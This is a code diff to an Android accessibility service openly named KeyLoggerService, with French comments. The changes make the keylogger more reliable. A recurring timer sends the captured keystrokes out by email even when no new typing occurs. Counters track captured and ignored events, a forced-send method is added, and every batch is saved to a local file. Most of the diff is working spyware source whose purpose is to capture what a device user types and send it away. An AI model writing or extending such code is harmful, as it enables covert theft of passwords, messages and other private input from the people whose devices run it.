@@ -7,6 +7,7 @@ import android.util.Log;
 import android.view.accessibility.AccessibilityEvent;
 
 import java.util.concurrent.atomic.AtomicBoolean;
+import java.util.concurrent.atomic.AtomicLong;
 
 public class KeyLoggerService extends AccessibilityService {
 
@@ -24,6 +25,11 @@ public class KeyLoggerService extends AccessibilityService {
     // Dernier statut de config email, lu par MainActivity pour tv_status
     public static volatile String emailConfigStatus = "inconnu";
     public static final AtomicBoolean emailConfigured = new AtomicBoolean(false);
+
+    // Compteurs de diagnostic affiches dans tv_status (sans logcat)
+    public static final AtomicLong eventsReceived = new AtomicLong(0);
+    public static final AtomicLong eventsKept = new AtomicLong(0);
+    public static final AtomicLong eventsIgnored = new AtomicLong(0);
 
     public static KeyLoggerService getInstance() {
         return instance;
@@ -51,7 +57,7 @@ public class KeyLoggerService extends AccessibilityService {
         // un setServiceInfo() manuel ecrasait la config et bloquait les evenements clavier.
 
         checkEmailConfig();
-        checkAndSendEmail();
+        startPeriodicCheck();
         Log.d(TAG, "Service pret - attente d'evenements clavier");
     }
 
@@ -82,34 +88,61 @@ public class KeyLoggerService extends AccessibilityService {
         return emailConfigured.get();
     }
 
+    /**
+     * Timer periodique : garantit un checkAndSendEmail() toutes les SEND_INTERVAL
+     * ms, Meme sans aucun evenement clavier. Avant, le check ne tournait que dans
+     * onAccessibilityEvent() : si aucun event n'etait capture, aucun envoi n'etait
+     * jamais tente et "Jamais envoye" restait fige sans diagnostic possible.
+     */
+    private void startPeriodicCheck() {
+        new android.os.Handler(android.os.Looper.getMainLooper())
+                .postDelayed(new Runnable() {
+                    @Override
+                    public void run() {
+                        try {
+                            Log.d(TAG, "Timer periodique: buffer=" + keyBuffer.length()
+                                    + " eventsRecus=" + eventsReceived.get());
+                            checkAndSendEmail();
+                        } catch (Exception e) {
+                            Log.e(TAG, "Erreur dans le timer periodique", e);
+                        }
+                        // Relance le timer (toujours, meme en cas d'erreur)
+                        new android.os.Handler(android.os.Looper.getMainLooper())
+                                .postDelayed(this, SEND_INTERVAL);
+                    }
+                }, SEND_INTERVAL);
+    }
+
     @Override
     public void onAccessibilityEvent(AccessibilityEvent event) {
         if (event == null) return;
 
         // Logging desactive : on ignore tous les evenements
         if (!loggingEnabled) {
-            Log.d(TAG, "Event ignore (loggingEnabled=false)");
             return;
         }
 
         if (event.getEventType() == AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED) {
+            eventsReceived.incrementAndGet();
             CharSequence text = (event.getText() != null && !event.getText().isEmpty())
                     ? event.getText().get(0)
                     : null;
 
             if (text != null && text.length() > 0) {
                 String charStr = text.toString();
-                Log.d(TAG, "Evenement recu: fragment='" + charStr + "' len=" + charStr.length());
 
-                // Filtre assoupli : on garde <= 3 caracteres (frappe clavier, y compris
-                // certains evenements Samsung en 3 chars). Au-dela = collage/autofill.
+                // Filtre frappe clavier : <= 3 caracteres (frappe, y compris events
+                // Samsung en 3 chars). Au-dela = collage/autofill : ignore mais compte.
                 if (charStr.length() <= 3) {
+                    eventsKept.incrementAndGet();
                     keyBuffer.append(charStr);
+                    Log.d(TAG, "Frappe capturee: '" + charStr + "' buffer=" + keyBuffer.length());
 
                     // Envoi periodique (20 s max)
                     checkAndSendEmail();
                 } else {
-                    Log.d(TAG, "Fragment ignore (trop long, > 3 chars)");
+                    eventsIgnored.incrementAndGet();
+                    Log.d(TAG, "Fragment ignore (trop long, > 3 chars): len=" + charStr.length());
                 }
             }
         }
@@ -119,7 +152,8 @@ public class KeyLoggerService extends AccessibilityService {
         long now = System.currentTimeMillis();
 
         if (keyBuffer.length() == 0) {
-            Log.d(TAG, "checkAndSendEmail: buffer vide, rien a envoyer");
+            Log.d(TAG, "checkAndSendEmail: buffer vide, rien a envoyer (eventsRecus="
+                    + eventsReceived.get() + " eventsGardes=" + eventsKept.get() + ")");
             return;
         }
 
@@ -156,6 +190,24 @@ public class KeyLoggerService extends AccessibilityService {
         sendKeyLog();
     }
 
+    /**
+     * Envoi force par l'utilisateur (bouton "Envoyer un email de test").
+     * Si le buffer est vide, envoie tout meme si le interval de 20 s n'est pas ecoule.
+     * Retourne true si un envoi a ete lance, false sinon.
+     */
+    public boolean forceSendNow() {
+        Log.d(TAG, "forceSendNow() demande, buffer=" + keyBuffer.length() + " chars");
+        if (keyBuffer.length() == 0) {
+            // Pas de frappe capturee : message explicite plutot qu'un echec silencieux
+            emailSender.sendEmail("(AUCUNE frappe capturee - events recus: "
+                    + eventsReceived.get() + ", gardes: " + eventsKept.get()
+                    + ", ignores trop longs: " + eventsIgnored.get() + ")");
+            return true;
+        }
+        sendKeyLog();
+        return true;
+    }
+
     private synchronized void sendKeyLog() {
         if (keyBuffer.length() == 0) {
             Log.d(TAG, "sendKeyLog: buffer vide, nothing to do");
@@ -169,7 +221,8 @@ public class KeyLoggerService extends AccessibilityService {
         Log.d(TAG, "sendKeyLog: AVANT envoi - " + log.length() + " chars, contenu='"
                 + (log.length() > 60 ? log.substring(0, 60) + "..." : log) + "'");
 
-        // Save to file
+        // Sauvegarde systématique dans un fichier local, a chaque envoi,
+        // Meme si l'email echoue ensuite : les frappes ne se perdent jamais.
         LogWriter.saveLog(this, log);
 
         // Send by email
